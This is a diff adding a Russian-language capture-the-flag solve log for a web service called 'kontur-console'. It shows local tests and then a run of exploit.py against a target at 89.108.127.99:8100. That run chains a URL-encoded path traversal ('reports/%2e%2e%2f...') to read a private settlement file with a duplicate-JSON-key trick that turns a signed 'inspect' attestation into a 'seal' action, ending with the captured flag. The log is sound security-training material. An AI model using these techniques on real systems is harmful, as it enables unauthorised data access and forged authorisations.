@@ -1,0 +1,66 @@
+$ sha256sum source2.zip
+88fda218a94df74d42c249d6a5fc84a5d23d4365d98a77899c69491952702459  source2.zip  (10 540 Б)
+
+### состав (9 файлов, 76 КБ, ELF нет — 0 совпадений по file)
+app/__init__.py  app/settings.py  app/security.py  app/persistence.py
+app/routes/api.py  app/static/console.js  app/static/styles.css
+app/templates/index.html  wsgi.py
+
+### flag-sweep (дешёвый шаг первым)
+$ grep -rEao 'CTF365\{[^}]{1,200}\}' work/     # пусто
+$ strings -el по каждому файлу                 # пусто
+$ printf 'CTF365{TESTCONTROL}' | grep -oE 'CTF365\{[^}]{1,200}\}'
+CTF365{TESTCONTROL}                              # контроль регэкспа пройден
+
+### локальная проверка обеих гипотез на ВЫДАННОМ коде (до обращения к цели)
+$ python3 (импорт app.security, копирование проверок из app/routes/api.py)
+parse_auth_record (чему верим)  -> {'scope': 'inspect', 'receipt_ref': 'OBS-2610-042', 'case_ref': 'RCL-2610-0042-REVIEW', 'subject': 'analyst:shift-a', 'window': '2026-10-16'}
+json.loads (чем действуем)      -> {'window': '2026-10-16', 'subject': 'analyst:shift-a', 'case_ref': 'RCL-SECRET', 'receipt_ref': 'ARC-SECRET', 'scope': 'seal'}
+reports/../../private/settlement-window.json     regexp=True parts=False inside=True -> блокируется
+reports/%2e%2e%2f%2e%2e%2fprivate%2fsettlement   regexp=True parts=True  inside=True -> ПРОПУСКАЕТ
+   разрешается в: /srv/clearing-data/private/settlement-window.json
+
+### полный локальный прогон цепочки (uvicorn на выданном коде, FLAG подставной)
+=== сервер ===
+INFO:     Uvicorn running on http://127.0.0.1:8123
+=== 2. чтение приватного контекста через exports/download ===
+HTTP 200
+{ "protected_case_ref": "RCL-2610-0042-FF62F75BD168",
+  "authorization_receipt": "ARC-DEBC1617B9A81DA4877F537E", ... }
+=== 4. dispatch: дубль ключей ===
+HTTP 200
+{"result":"settlement_sealed","case_ref":"RCL-2610-0042-FF62F75BD168","control_marker":"CTF365{LOCAL_TEST_NOT_REAL}","window":"2026-10-16"}
+=== ФЛАГ ===
+CTF365{LOCAL_TEST_NOT_REAL}
+EXIT=0
+
+### прогон против цели 89.108.127.99:8100
+$ python3 exploit.py
+=== 0. health ===
+{"status":"ok","service":"kontur-console"}
+
+=== 1. гостевая сессия ===
+HTTP 200 {"subject":"analyst:shift-a","role":"shift_analyst","display_name":"Дежурный аналитик"}
+
+=== 2. чтение приватного контекста через exports/download ===
+path=reports/%2e%2e%2f%2e%2e%2fprivate%2fsettlement-window.json
+HTTP 200
+{
+ "window": "2026-10-16",
+ "protected_case_ref": "RCL-2610-0042-E41C091A34D1",
+ "authorization_receipt": "ARC-315505E1118E44EAF4383FD4",
+ "reason": "unposted net position in external settlement window",
+ "status": "pending_controller_attestation"
+}
+
+=== 3. легитимная inspect-аттестация (её и подпишут) ===
+HTTP 200
+подписано: case=RCL-2610-0042-REVIEW scope=inspect
+
+=== 4. dispatch: дубль ключей "attestation" и "signature" ===
+HTTP 200
+{"result":"settlement_sealed","case_ref":"RCL-2610-0042-E41C091A34D1","control_marker":"CTF365{tw0_p4rs3rs_0n3_s1gn4tur3}","window":"2026-10-16"}
+
+=== ФЛАГ ===
+CTF365{tw0_p4rs3rs_0n3_s1gn4tur3}
+EXIT=0
